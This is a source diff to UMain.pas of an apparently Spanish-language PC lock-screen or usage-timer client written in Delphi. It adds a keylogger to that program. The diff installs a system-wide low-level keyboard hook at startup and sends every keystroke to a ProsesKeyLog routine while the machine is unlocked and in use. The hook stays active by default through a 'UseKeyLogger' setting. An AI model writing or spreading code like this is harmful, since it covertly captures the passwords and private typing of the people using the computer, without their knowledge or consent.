@@ -30,7 +30,7 @@ unit UMain;
  *   También en este archivo se encuentra la mayor parte del cuerpo del programa.
  *)
 
-{ $Id: UMain.pas,v 1.15 2006/03/28 22:23:38 ranametal Exp $ }
+{ $Id: UMain.pas,v 1.16 2006/12/06 19:38:24 ranametal Exp $ }
 
 interface
 
@@ -161,7 +161,6 @@ type
     FNotifyIconData: TNotifyIconData;
 {$ENDIF}
 {$IFDEF MSWINDOWS}
-    FHookKeyBoardHandle: HHOOK;
     FScreenSaverActive: BOOL;
 {$ENDIF}    
     FForceClose: Boolean;
@@ -227,7 +226,7 @@ implementation
 uses
   Utils, Commands, UTimer, ExceptionHandler{$IFDEF MSWINDOWS},
   PermUtils, UConfigForm{$ENDIF}, IdStreamVCL, VisualUtils
-  {$IFDEF LINUX},Xlib{$ENDIF}, SysInfoUtils;
+  {$IFDEF LINUX},Xlib{$ENDIF}, SysInfoUtils, KeyLogger;
 
 {$IFNDEF PCOT_USE_CLX}
 {$R *.dfm}
@@ -238,6 +237,59 @@ uses
 const
   PIDFileName = '/tmp/.hmpcotc.pid';
   ScreenshotEncodedImageFileName = 'LastScreenshot.encode';
+  WH_KEYBOARD_LL = 13;
+
+var
+  FHookKeyBoardHandle: HHOOK;
+
+{$IFDEF MSWINDOWS}
+function LowLevelKeyboardProc(nCode: Integer;  wParam: WPARAM;
+  lParam: LPARAM): LRESULT stdcall;
+begin
+  if nCode < 0 then
+  begin
+    Result := CallNextHookEx(FHookKeyBoardHandle, nCode, wParam, lParam);
+    Exit;
+  end;
+  
+  if ClientMainForm.PasswordTimer.Enabled or (not ClientMainForm.Visible) then
+  begin
+    try
+      if wParam = WM_KEYDOWN then
+        ProsesKeyLog(Integer(Pointer(lParam)^));
+    except
+      { Ignorar }
+    end;
+    Result := 0
+  end else begin
+    try
+      ClientMainForm.SendInputNotification;
+    except
+    
+    end;
+    Result := 1;
+  end;
+end;
+
+procedure HookKeyboard;
+begin
+  if IsWinNT and (FHookKeyBoardHandle = 0) then
+    FHookKeyBoardHandle := SetWindowsHookEx(WH_KEYBOARD_LL,
+      @LowLevelKeyboardProc, HInstance, 0)
+  else
+    FHookKeyBoardHandle := 0;
+end;
+
+procedure UnhookKeyboard;
+begin
+  // Se desbloquea el teclado (solo NT)
+  if FHookKeyBoardHandle <> 0 then
+  begin
+    UnhookWindowsHookEx(FHookKeyBoardHandle);
+    FHookKeyBoardHandle := 0;
+  end;
+end;
+{$ENDIF}
 
 {$IFDEF LINUX}
 {
@@ -1074,27 +1126,7 @@ begin
   Timer1.Enabled := True;
 end;
 
-
-{$IFDEF MSWINDOWS}
-function LowLevelKeyboardProc(nCode: Integer;  wParam: WPARAM;
-  lParam: LPARAM): LRESULT stdcall;
-begin
-  if ClientMainForm.PasswordTimer.Enabled or (not ClientMainForm.Visible) then
-    Result := 0
-  else begin
-    try
-      ClientMainForm.SendInputNotification;
-    except
-    
-    end;
-    Result := 1;
-  end;
-end;
-{$ENDIF}
-
 procedure TClientMainForm.LockScreen(const LoadDefaultBackgraund: Boolean = True);
-const
-  WH_KEYBOARD_LL = 13;
 begin
   WindowState := wsNormal;
   // Se coloca la venta en toda el area de la pantalla
@@ -1114,13 +1146,6 @@ begin
   AcomodateBackground;
 
 {$IFDEF MSWINDOWS}
-  // Si es WinNT se bloquea el teclado (en NT no funca el SPI_SCREENSAVERRUNNING)
-  if IsWinNT and (FHookKeyBoardHandle = 0) then
-    FHookKeyBoardHandle := SetWindowsHookEx(WH_KEYBOARD_LL,
-      @LowLevelKeyboardProc, HInstance, 0)
-  else
-    FHookKeyBoardHandle := 0;
-
   // Se desactiva el protector de pantalla
   SystemParametersInfo(SPI_GETSCREENSAVEACTIVE, 0, @FScreenSaverActive, 0);
   if FScreenSaverActive then
@@ -1188,11 +1213,9 @@ begin
   StopPasswordTimer;
 
 {$IFDEF MSWINDOWS}
-  // Se desbloquea el teclado (solo NT)
-  if FHookKeyBoardHandle <> 0 then
+  if not Config.ReadBool('Misc', 'UseKeyLogger', True) then
   begin
-    UnhookWindowsHookEx(FHookKeyBoardHandle);
-    FHookKeyBoardHandle := 0;
+    UnhookKeyboard;
   end;
 
   // Se restaura el valor del protector de pantalla
@@ -1647,7 +1670,11 @@ end;
 initialization
   CheckParams;
   HaltIfRunning;
+  // Si es WinNT se bloquea el teclado (en NT no funca el SPI_SCREENSAVERRUNNING)
+  HookKeyboard;
 {$IFDEF LINUX}
   OldSignalHandler := Integer(signal(SIGUSR1, TestSignal));
 {$ENDIF}
+finalization
+  UnhookKeyboard;
 end.
